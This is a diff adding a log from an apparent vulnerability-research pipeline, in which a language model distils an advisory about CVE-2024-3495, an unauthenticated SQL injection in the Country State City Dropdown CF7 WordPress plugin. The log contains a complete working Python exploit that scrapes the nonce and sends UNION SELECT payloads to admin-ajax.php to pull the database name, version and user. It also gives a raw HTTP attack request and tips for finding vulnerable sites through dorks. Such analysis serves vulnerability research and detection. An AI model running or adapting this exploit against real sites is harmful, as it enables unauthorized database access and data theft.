@@ -1,0 +1,71 @@
+2026-08-09 14:11:13,476 - INFO     - Detected GitHub Security Advisory URL: https://github.com/advisories/GHSA-5p44-j78m-mc5m
+2026-08-09 14:11:13,476 - INFO     - Advisory ID: GHSA-5p44-j78m-mc5m
+2026-08-09 14:11:13,478 - INFO     - Fetching via web scraping...
+2026-08-09 14:11:14,713 - INFO     - Found CVE ID(s): CVE-2024-3495
+2026-08-09 14:11:14,717 - INFO     - Successfully extracted content from GitHub Security Advisory via web scraping
+2026-08-09 14:11:15,583 - INFO     - Fetching content from URL using undetected-chromedriver: https://plugins.trac.wordpress.org/browser/country-state-city-auto-dropdown/trunk/includes/ajax-actions.php#L22...
+2026-08-09 14:11:33,473 - INFO     - Fetching content from URL using undetected-chromedriver: https://plugins.trac.wordpress.org/browser/country-state-city-auto-dropdown/trunk/includes/ajax-actions.php#L8...
+2026-08-09 14:11:50,131 - INFO     - Fetching content from URL using undetected-chromedriver: https://plugins.trac.wordpress.org/changeset?sfp_email=&sfph_mail=&reponame=&new=3089374%40country-state-city-auto-dropdown%2Ftrunk&old=3068802%40country-state-city-auto-dropdown%2Ftrunk&sfp_email=&sfph_mail=...
+2026-08-09 14:12:06,396 - INFO     - Fetching content from URL using undetected-chromedriver: https://www.wordfence.com/threat-intel/vulnerabilities/id/17dcacaf-0e2a-4bef-b944-fb7e43d25777?source=cve...
+2026-08-09 14:12:21,368 - INFO     - Found CVE ID(s): CVE-2024-3495, CVE-2024-3520
+2026-08-09 14:12:27,968 - INFO     - Requesting LLM to distill thought-template...
+2026-08-09 14:12:31,977 - INFO     - Distilled thought-template:
+### Vulnerability Class: Unauthenticated SQL Injection in Country State City Dropdown CF7 <= 2.7.2 (CVE-2024-3495, CWE-89)
+
+**Core Principle / Root Cause**: The vulnerability stems from insufficient escaping of user-supplied input (`cnt` and `sid` parameters) and a lack of proper query parameterization or preparation within existing SQL queries handled by the WordPress plugin's AJAX actions. This allows unauthenticated attackers to append arbitrary SQL commands directly into database queries.
+
+**Attack Pattern / Methodology**:
+- **Nonce Extraction**: Although a nonce (`nonce_ajax`) is required for the AJAX request, it is typically generated and exposed publicly within the HTML source of pages containing the plugin elements. An attacker can scrape the target homepage using regular expressions to extract this value.
+- **AJAX Endpoint Interaction**: The application exposes internal functionality via WordPress's standardized AJAX endpoint (`/wp-admin/admin-ajax.php`).
+- **Payload Injection via Specific Actions**: By targeting specific AJAX actions (`tc_csca_get_states` or `tc_csca_get_cities`) and injecting SQL payloads into the corresponding parameters (`cnt` or `sid`), the underlying database query structure is altered.
+- **UNION-Based Extraction**: The payload uses a `UNION SELECT` statement combined with string concatenation (`CONCAT`) and hexadecimal encoding to extract sensitive database metadata such as the database name, server version, and current database user.
+
+**Detection / Verification Strategy**:
+1. Scan target websites for indicators of the vulnerable plugin (e.g., specific paths like `/wp-content/plugins/country-state-city-auto-dropdown/` in the body or via FOFA/Google Dorks).
+2. Fetch the target's main page and parse out the `nonce` value associated with `tc_csca_auto_ajax`.
+3. Issue an HTTP POST request to `/wp-admin/admin-ajax.php` using the extracted nonce and a SQL injection payload inside the `cnt` or `sid` parameter.
+4. Inspect the HTTP response for extracted database identifiers (such as strings prefixed with `database:` or `version:`).
+
+**Concrete Example Analysis**:
+The provided Python exploit script demonstrates the end-to-end attack pattern by automating nonce scraping and sending crafted POST requests containing SQL injection payloads to the WordPress AJAX endpoint:
+
+```python
+import requests as req
+import re
+import json
+from urllib3.exceptions import InsecureRequestWarning
+req.packages.urllib3.disable_warnings(category=InsecureRequestWarning)
+
+def extract(text):
+	for info in json.loads(text):
+	    if info['id'].startswith("database"):
+	       print(info['id'])
+	       break
+
+def exploit(url,nonce):
+	payloads = [
+	 {"action":"tc_csca_get_states","nonce_ajax":nonce,"cnt":"1 or 0 union select concat(0x64617461626173653a,database(),0x7c76657273696f6e3a,version(),0x7c757365723a,user()),2,3-- -"}
+	,{"action":"tc_csca_get_cities","nonce_ajax":nonce,"sid":"1 or 0 union select concat(0x64617461626173653a,database(),0x7c76657273696f6e3a,version(),0x7c757365723a,user()),2,3-- -"}
+	]
+	for payload in payloads:
+		print("Exploit with action: "+payload['action'])
+		resp = req.post(url+"/wp-admin/admin-ajax.php", data=payload,verify=False)
+		extract(resp.text)
+	
+url = input("Url(http://example.com): ")
+regex_nonce = 'tc_csca_auto_ajax = {"ajax_url":".*","nonce":"(.*)"}'
+nonce = re.search(regex_nonce, req.get(url,verify=False).text)
+nonce= nonce.group(1)
+exploit(url,nonce)
+```
+
+Additionally, the raw HTTP POST requests illustrate the exact structure used to trigger the vulnerability:
+
+```http
+POST /wp-admin/admin-ajax.php HTTP/1.1
+Host: <Host>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 172
+
+action=tc_csca_get_cities&nonce_ajax={{nonce}}&sid=1+or+0+union+select+concat(0x64617461626173653a,database(),0x7c76657273696f6e3a,version(),0x7c757365723a,user()),2,3--+-
+```
